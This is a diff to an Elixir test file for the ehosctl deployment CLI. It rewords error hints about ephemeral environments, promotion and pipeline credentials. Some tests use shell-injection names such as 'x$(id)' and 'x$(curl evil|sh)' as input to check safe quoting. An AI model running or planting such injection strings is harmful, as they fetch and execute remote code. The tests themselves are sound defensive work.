@@ -27,7 +27,7 @@ defmodule Ehosctl.DeployBuildTest do
                   "  Type                   ephemeral\n  Application            ledger\n  Environment template   small\n" <>
                   "  Expires                5 November 2026, 09:00 UTC\n"
   @stays "The ephemeral environment ledger-try, which ehosctl created for the deployment, " <>
-           "stays until it expires. Run `ehosctl env remove ledger-try` to remove it.\n"
+           "stays until it expires. `ehosctl env remove ledger-try` removes it sooner.\n"
   @at_application "This application has the maximum number of ephemeral environments: 3. " <>
                     "Remove one, then try again."
 
@@ -232,8 +232,9 @@ defmodule Ehosctl.DeployBuildTest do
       {1, "", stderr} = ehosctl(deploy(["--build", @commit]), opts)
 
       assert stderr ==
-               "ehosctl: No build of ledger matches. Run `ehosctl builds list ledger` to see the " <>
-                 "builds of the application.\n"
+               "ehosctl: No build of ledger matches.\nWhat to do:\n" <>
+                 "  To see the builds of the application, run:\n" <>
+                 "  ehosctl builds list ledger --installation local\n"
 
       answer(provider, 422, %{
         "error" => "repository_required",
@@ -268,8 +269,10 @@ defmodule Ehosctl.DeployBuildTest do
       assert ehosctl(["deploy", "ledger", "--env", "production", "--build", @commit], opts) ==
                {1, "",
                 "ehosctl: Production takes a version only by a promotion. Deploy the version to " <>
-                  "an ephemeral environment of ledger first. Then run `ehosctl promote ledger " <>
-                  "--candidate DEPLOYMENT --env production`.\n"}
+                  "an ephemeral environment of ledger first.\nWhat to do:\n" <>
+                  "  Then, to promote it, run:\n" <>
+                  "  ehosctl promote ledger --candidate DEPLOYMENT --env production " <>
+                  "--installation local\n"}
     end
 
     test "says to promote, without the command, when the application's name holds a character a terminal acts on",
@@ -282,7 +285,7 @@ defmodule Ehosctl.DeployBuildTest do
       assert ehosctl(["deploy", @odd, "--env", "production", "--build", @commit], opts) ==
                {1, "",
                 "ehosctl: Production takes a version only by a promotion. Deploy the version to " <>
-                  ~S[an ephemeral environment of "x$(id)'\e" first. Then promote it.] <> "\n"}
+                  ~S[an ephemeral environment of "x$(id)'\e" first.] <> "\n"}
     end
   end
 
@@ -545,8 +548,8 @@ defmodule Ehosctl.DeployBuildTest do
       assert stderr |> String.split("\n") |> Enum.take(-2) ==
                [
                  "The ephemeral environment x$(curl evil|sh), which ehosctl created for the " <>
-                   "deployment, stays until it expires. Run `ehosctl env remove 'x$(curl evil|sh)'` " <>
-                   "to remove it.",
+                   "deployment, stays until it expires. `ehosctl env remove 'x$(curl evil|sh)'` " <>
+                   "removes it sooner.",
                  ""
                ]
     end
@@ -585,8 +588,8 @@ defmodule Ehosctl.DeployBuildTest do
                  "code" => "no_room",
                  "message" =>
                    "The quota has no room.\nThe ephemeral environment ledger-try, which ehosctl " <>
-                     "created for the deployment, stays until it expires. Run `ehosctl env " <>
-                     "remove ledger-try` to remove it.",
+                     "created for the deployment, stays until it expires. `ehosctl env " <>
+                     "remove ledger-try` removes it sooner.",
                  "created_environment" => @created
                }
              }
@@ -710,12 +713,14 @@ defmodule Ehosctl.DeployBuildTest do
                {3, "",
                 "ehosctl: A pipeline's credential may only make, deploy to and remove its " <>
                   "application's ephemeral environments. --create-env reads the environment " <>
-                  "first, which a pipeline's credential cannot. In a GitHub Actions job, run " <>
-                  "`ehosctl env create ledger-try --app ledger --template small` if the " <>
-                  "environment does not exist, then deploy without --create-env.\n"}
+                  "first, which a pipeline's credential cannot. In a GitHub Actions job, create " <>
+                  "the environment if it does not exist, then deploy without --create-env.\n" <>
+                  "What to do:\n  To create it, run:\n" <>
+                  "  ehosctl env create ledger-try --app ledger --template small " <>
+                  "--installation local\n"}
 
       {3, "", stderr} = ehosctl(create_env("ledger-try", ["--no-role-bindings"]), opts)
-      assert stderr =~ "run `ehosctl env create ledger-try --app ledger --no-role-bindings` if"
+      assert stderr =~ "\n  ehosctl env create ledger-try --app ledger --no-role-bindings "
 
       assert FakeProvider.requests(provider, "POST /api/v1/environments") == []
       assert requests(provider) == []
@@ -732,8 +737,7 @@ defmodule Ehosctl.DeployBuildTest do
                 "ehosctl: A pipeline's credential may only make, deploy to and remove its " <>
                   "application's ephemeral environments. --create-env reads the environment " <>
                   "first, which a pipeline's credential cannot. In a GitHub Actions job, create " <>
-                  "the environment with `ehosctl env create` if it does not exist, then deploy " <>
-                  "without --create-env.\n"}
+                  "the environment if it does not exist, then deploy without --create-env.\n"}
 
       assert requests(provider) == []
     end
